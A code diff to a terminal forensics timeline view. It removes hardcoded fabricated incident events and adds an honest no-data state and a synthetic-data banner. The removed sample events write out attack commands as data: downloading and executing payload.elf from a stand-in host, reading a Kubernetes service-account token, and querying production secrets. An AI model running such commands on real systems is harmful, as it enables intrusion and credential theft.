@@ -10,95 +10,48 @@ import { useTheme } from './theme.js';
 import {
   buildCausalTimeline,
   identifyRootCause,
-  calculateDwellTime,
-  renderAsciiTimeline
+  calculateDwellTime
 } from '../engine/timeline.js';
 
+/**
+ * D-4: this view previously fell back to a hardcoded five-event
+ * incident (webshell -> token exfil -> secrets vault) whenever the
+ * caller passed no `initialEvents` — which is how App wires it — and
+ * presented that invented incident, its root cause and its dwell time
+ * as forensic fact. The default events are deleted. With no events
+ * supplied the view shows an honest no-data-source state; root cause
+ * and dwell time are UNKNOWN, not derived from fabricated events.
+ * Caller-supplied events flagged `synthetic: true` are bannered as
+ * synthetic (the timeline engine drops the flag when building nodes,
+ * so it is read from the raw input here).
+ */
 export function TimelineView({ onReturn = null, initialEvents = null }) {
   const theme = useTheme();
   const { exit } = useApp();
 
-  const defaultEvents = useMemo(() => [
-    {
-      id: 'evt-1',
-      timestamp: Date.now() - 120000,
-      type: 'NETWORK_INGRESS',
-      title: 'Inbound Ingress Connection on Port 8080',
-      entity: 'ingress-nginx',
-      srcIp: '198.51.100.42',
-      dstPort: 8080,
-      mitreTechnique: 'T1190',
-      severity: 'MEDIUM',
-      sourceModule: 'suricata',
-      message: 'External connection to web frontend API'
-    },
-    {
-      id: 'evt-2',
-      timestamp: Date.now() - 115000,
-      type: 'PROCESS_EXEC',
-      title: 'Vulnerable SpringBoot WebShell Invocation',
-      entity: 'web-frontend',
-      pid: 1042,
-      ppid: 1,
-      command: '/bin/sh -c curl -O http://198.51.100.42/payload.elf',
-      file: 'payload.elf',
-      mitreTechnique: 'T1505.003',
-      severity: 'CRITICAL',
-      sourceModule: 'falco',
-      message: 'Spawned shell command from JVM worker process'
-    },
-    {
-      id: 'evt-3',
-      timestamp: Date.now() - 95000,
-      type: 'FILE_WRITE_THEN_EXEC',
-      title: 'Payload Dropped & Chmod Execution',
-      entity: 'web-frontend',
-      pid: 1088,
-      ppid: 1042,
-      command: 'chmod +x /tmp/payload.elf && /tmp/payload.elf',
-      file: '/tmp/payload.elf',
-      mitreTechnique: 'T1059.004',
-      severity: 'CRITICAL',
-      sourceModule: 'falco',
-      message: 'Executed downloaded binary in temporary folder'
-    },
-    {
-      id: 'evt-4',
-      timestamp: Date.now() - 60000,
-      type: 'CREDENTIAL_DUMP',
-      title: 'Kubernetes ServiceAccount Token Exfiltration',
-      entity: 'web-frontend',
-      pid: 1088,
-      ppid: 1042,
-      command: 'cat /var/run/secrets/kubernetes.io/serviceaccount/token',
-      mitreTechnique: 'T1003',
-      severity: 'HIGH',
-      sourceModule: 'auditd',
-      message: 'Read cluster JWT service account token'
-    },
-    {
-      id: 'evt-5',
-      timestamp: Date.now() - 20000,
-      type: 'LATERAL_MOVEMENT',
-      title: 'API Server Query to Secrets Vault',
-      entity: 'kube-apiserver',
-      pid: 1205,
-      command: 'curl -k https://kubernetes.default/api/v1/namespaces/prod/secrets',
-      mitreTechnique: 'T1021',
-      severity: 'CRITICAL',
-      sourceModule: 'wazuh',
-      message: 'Unauthorized access to production namespace database credentials'
-    }
-  ], []);
+  const hasEvents = Array.isArray(initialEvents) && initialEvents.length > 0;
+  const isSynthetic = hasEvents && initialEvents.some((evt) => evt && evt.synthetic === true);
 
   const dag = useMemo(() => {
-    return buildCausalTimeline(initialEvents || defaultEvents);
-  }, [initialEvents, defaultEvents]);
+    return buildCausalTimeline(hasEvents ? initialEvents : []);
+  }, [hasEvents, initialEvents]);
 
   const [selectedIndex, setSelectedIndex] = useState(0);
   const [showBranchesOnly, setShowBranchesOnly] = useState(false);
 
-  const selectedNode = dag.nodes[selectedIndex] || dag.nodes[0];
+  // "Branches only" = events participating in a causal edge (as source
+  // or target); isolated events are hidden in that mode.
+  const displayNodes = useMemo(() => {
+    if (!showBranchesOnly) return dag.nodes;
+    const inBranch = new Set();
+    for (const edge of dag.edges) {
+      inBranch.add(edge.from);
+      inBranch.add(edge.to);
+    }
+    return dag.nodes.filter((node) => inBranch.has(node.id));
+  }, [dag, showBranchesOnly]);
+
+  const selectedNode = displayNodes[selectedIndex] || displayNodes[0] || null;
   const rootCause = useMemo(() => identifyRootCause(dag), [dag]);
   const dwellTime = useMemo(() => calculateDwellTime(dag), [dag]);
 
@@ -116,12 +69,13 @@ export function TimelineView({ onReturn = null, initialEvents = null }) {
       setSelectedIndex(idx => Math.max(0, idx - 1));
     }
     if (key.downArrow || input === 'j') {
-      setSelectedIndex(idx => Math.min(dag.nodes.length - 1, idx + 1));
+      setSelectedIndex(idx => Math.min(Math.max(0, displayNodes.length - 1), idx + 1));
     }
 
     // Toggle branches
     if (input === 'b' || input === 'B') {
       setShowBranchesOnly(v => !v);
+      setSelectedIndex(0);
     }
   });
 
@@ -136,45 +90,93 @@ export function TimelineView({ onReturn = null, initialEvents = null }) {
 
   const outgoingEdges = selectedNode ? (dag.adjacency.get(selectedNode.id) || []) : [];
 
+  const header = React.createElement(
+    Box,
+    {
+      justifyContent: 'space-between',
+      borderStyle: 'double',
+      borderColor: theme.border || 'cyan',
+      paddingX: 1,
+      marginBottom: 1
+    },
+    React.createElement(
+      Box,
+      null,
+      React.createElement(Text, { bold: true, color: 'cyan' }, '⚡ VIGILANTE ATTACK TIMELINE & CAUSAL DAG '),
+      React.createElement(Text, { color: 'gray' }, '| Multi-Stage Forensic Causality Analysis')
+    ),
+    hasEvents
+      ? React.createElement(
+          Box,
+          null,
+          React.createElement(Text, { color: 'yellow', bold: true }, `Events: ${dag.nodes.length} `),
+          React.createElement(Text, { color: 'gray' }, `| Causal Links: ${dag.edges.length} | `),
+          React.createElement(Text, { color: 'magenta', bold: true }, `Dwell Time: ${dwellTime.dwellTimeString ?? 'unknown'}`)
+        )
+      : React.createElement(
+          Text,
+          { color: 'yellow', bold: true },
+          'Events: unknown | Dwell Time: unknown'
+        )
+  );
+
+  const hotkeys = React.createElement(
+    Box,
+    { flexDirection: 'row', paddingX: 1, marginBottom: 1 },
+    React.createElement(Text, { color: 'yellow', bold: true }, '[↑/↓ or j/k] '),
+    React.createElement(Text, { color: 'white' }, 'Select Event  '),
+    React.createElement(Text, { color: 'cyan', bold: true }, '[b] '),
+    React.createElement(Text, { color: 'white' }, `Toggle Branches (${showBranchesOnly ? 'ONLY' : 'ALL'})  `),
+    React.createElement(Text, { color: 'gray' }, '[q/Esc] Return to Hub')
+  );
+
+  if (!hasEvents) {
+    return React.createElement(
+      Box,
+      { flexDirection: 'column', width: '100%' },
+      header,
+      hotkeys,
+      React.createElement(
+        Box,
+        { borderStyle: 'double', borderColor: 'yellow', flexDirection: 'column', padding: 1 },
+        React.createElement(
+          Text,
+          { color: 'yellow', bold: true },
+          '⚠ NO DATA SOURCE CONNECTED'
+        ),
+        React.createElement(
+          Text,
+          { color: 'white' },
+          'No incident events have been provided to this view, so there is no ' +
+            'timeline to analyse: root cause, causality and dwell time are UNKNOWN.'
+        ),
+        React.createElement(
+          Text,
+          { color: 'gray' },
+          'Pass `initialEvents` from a real incident/telemetry source to build the causal DAG here.'
+        )
+      )
+    );
+  }
+
   return React.createElement(
     Box,
     { flexDirection: 'column', width: '100%' },
+    header,
+    hotkeys,
 
-    // Header Bar
-    React.createElement(
-      Box,
-      {
-        justifyContent: 'space-between',
-        borderStyle: 'double',
-        borderColor: theme.border || 'cyan',
-        paddingX: 1,
-        marginBottom: 1
-      },
-      React.createElement(
-        Box,
-        null,
-        React.createElement(Text, { bold: true, color: 'cyan' }, '⚡ VIGILANTE ATTACK TIMELINE & CAUSAL DAG '),
-        React.createElement(Text, { color: 'gray' }, '| Multi-Stage Forensic Causality Analysis')
-      ),
-      React.createElement(
-        Box,
-        null,
-        React.createElement(Text, { color: 'yellow', bold: true }, `Events: ${dag.nodes.length} `),
-        React.createElement(Text, { color: 'gray' }, `| Causal Links: ${dag.edges.length} | `),
-        React.createElement(Text, { color: 'magenta', bold: true }, `Dwell Time: ${dwellTime.dwellTimeString}`)
-      )
-    ),
-
-    // Navigation hotkeys
-    React.createElement(
-      Box,
-      { flexDirection: 'row', paddingX: 1, marginBottom: 1 },
-      React.createElement(Text, { color: 'yellow', bold: true }, '[↑/↓ or j/k] '),
-      React.createElement(Text, { color: 'white' }, 'Select Event  '),
-      React.createElement(Text, { color: 'cyan', bold: true }, '[b] '),
-      React.createElement(Text, { color: 'white' }, `Toggle Branches (${showBranchesOnly ? 'ONLY' : 'ALL'})  `),
-      React.createElement(Text, { color: 'gray' }, '[q/Esc] Return to Hub')
-    ),
+    isSynthetic
+      ? React.createElement(
+          Box,
+          { borderStyle: 'single', borderColor: 'yellow', paddingX: 1, marginBottom: 1 },
+          React.createElement(
+            Text,
+            { color: 'yellow', bold: true },
+            '⚠ SYNTHETIC EVENTS: this timeline was built from synthetic/demo input, ' +
+              'not observed incident telemetry. Root cause and dwell time describe the demo data only.'
+          )
+        )
+      : null,
 
     // Split Content Pane
     React.createElement(
@@ -194,10 +196,17 @@ export function TimelineView({ onReturn = null, initialEvents = null }) {
         React.createElement(
           Text,
           { bold: true, color: 'cyan', marginBottom: 1 },
-          `CHRONOLOGICAL INCIDENT EVENTS (${dag.nodes.length})`
+          `CHRONOLOGICAL INCIDENT EVENTS (${displayNodes.length}${showBranchesOnly ? ` of ${dag.nodes.length}, branches only` : ''})`
         ),
-        dag.nodes.map((node, idx) => {
-          const isSelected = idx === selectedIndex;
+        displayNodes.length === 0
+          ? React.createElement(
+              Text,
+              { color: 'gray' },
+              'No events participate in a causal branch. Press [b] to show all events.'
+            )
+          : null,
+        displayNodes.map((node, idx) => {
+          const isSelected = selectedNode && node.id === selectedNode.id;
           const isRoot = node.id === rootCause.rootCauseNode?.id;
           const sevColor = getSeverityColor(node.severity);
 
@@ -255,7 +264,7 @@ export function TimelineView({ onReturn = null, initialEvents = null }) {
           React.createElement(Text, { color: 'gray' }, `Details:          ${selectedNode.details}`),
           React.createElement(Box, { height: 1 }),
           React.createElement(Text, { color: 'green', bold: true }, `Downstream Causality (${outgoingEdges.length}):`),
-          outgoingEdges.length === 0 
+          outgoingEdges.length === 0
             ? React.createElement(Text, { color: 'gray' }, '  └─ Terminal event in attack branch (no further causality)')
             : outgoingEdges.map((edge, i) => (
                 React.createElement(
